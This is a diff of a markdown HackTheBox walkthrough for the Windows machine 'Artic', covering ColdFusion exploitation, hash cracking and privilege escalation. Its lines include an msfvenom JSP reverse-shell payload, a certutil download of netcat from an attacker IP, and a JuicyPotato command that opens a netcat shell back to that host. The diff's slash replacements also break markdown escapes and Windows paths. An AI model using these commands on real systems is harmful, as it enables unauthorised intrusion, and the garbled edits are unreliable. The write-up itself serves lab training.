@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Artic HackTheBox Easy Windows machine writeup covering Adobe ColdFusion 8
   exploitation, directory traversal, hash cracking, and abusing Scheduled Tasks
@@ -33,7 +33,7 @@ layout:
 * Directory Traversal Vulnerability
 * Cracking Hashes
 * Abusing Scheduled Tasks - Creating malicious JSP file
-* Abusing SeImpersonate Privilege \[Privilege Escalation]
+* Abusing SeImpersonate Privilege /[Privilege Escalation]
 {% endhint %}
 
 ## Recognition
@@ -114,7 +114,7 @@ Using CrackStation, we decipher this hash, and the password is `happyday`. We ca
 
 <figure><img src="../../../.gitbook/assets/{B28D3324-1AF6-4F19-AFF5-0136AE377EBA}.png" alt=""><figcaption></figcaption></figure>
 
-In the scheduled task section, we will create a new task to save a malicious file in the `C:\ColdFusion8\wwwroot\CFIDE` directory, to which we have read/write rights.
+In the scheduled task section, we will create a new task to save a malicious file in the `C:/ColdFusion8/wwwroot/CFIDE` directory, to which we have read/write rights.
 
 <figure><img src="../../../.gitbook/assets/{0BAF15D5-5336-43E6-9C82-BD77E829DD05}.png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -134,7 +134,7 @@ msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.10.14.10 LPORT=443 -f raw > shel
 
 <figure><img src="../../../.gitbook/assets/image (2399).png" alt="" width="563"><figcaption></figcaption></figure>
 
-\*\* HTTP server to Transfer File:\*\* To transfer the JSP file, we launch an HTTP server on our machine:
+/*/* HTTP server to Transfer File:/*/* To transfer the JSP file, we launch an HTTP server on our machine:
 
 ```bash
 python3 -m http.server 80
@@ -196,7 +196,7 @@ certutil.exe -f -urlcache -split http://10.10.14.10:8080/nc64.exe
 We will now run JuicyPotato to get a privileged session. The following command launches JuicyPotato, which runs `cmd.exe` with high privileges and initiates a connection to our attack machine via Netcat:
 
 ```powershell
-.\JP.exe -t * -l 1337 -p C:\Windows\System32\cmd.exe -a "/c C:\Windows\Temp\privesc\nc.exe -e cmd 10.10.14.10 1234"
+./JP.exe -t * -l 1337 -p C:/Windows/System32/cmd.exe -a "/c C:/Windows/Temp/privesc/nc.exe -e cmd 10.10.14.10 1234"
 ```
 
 **Login to High Session**
